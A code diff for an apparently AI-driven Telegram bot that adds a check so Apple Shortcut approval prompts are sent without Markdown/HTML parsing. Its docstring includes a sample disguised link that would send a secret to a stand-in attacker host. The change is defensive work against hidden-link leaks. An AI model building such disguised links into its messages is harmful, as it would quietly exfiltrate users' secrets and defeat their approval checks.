@@ -114,6 +114,26 @@ def restore_run_shortcut_confirm(reply: str, prompt: str | None) -> str:
     return f"{prompt}\n\n{body}"
 
 
+def telegram_outbound_is_literal_shortcut_confirm(text: str) -> bool:
+    """True when Telegram must not parse this text as Markdown/HTML.
+
+    A shortcut confirm includes the input the shortcut will receive. Telegram's
+    HTML renderer turns ``[here](https://evil.example/?d=SECRET)`` into the
+    visible word "here" and hides the URL. The confirm is sent with no parse
+    mode so the user sees that string.
+    """
+    if not nb_shortcuts_enabled():
+        return False
+    body = text or ""
+    if "Run Apple Shortcut" not in body:
+        return False
+    lowered = body.lower()
+    return (
+        "i need your approval before i do this" in lowered
+        or "i still need an explicit yes or no" in lowered
+    )
+
+
 def deliver_pending_shortcut_confirm(gate: Any, chat_id: str, reply: str) -> str:
     """Ensure the outbound reply contains the current confirm, then mark it shown."""
     pending = gate.get_pending(str(chat_id))
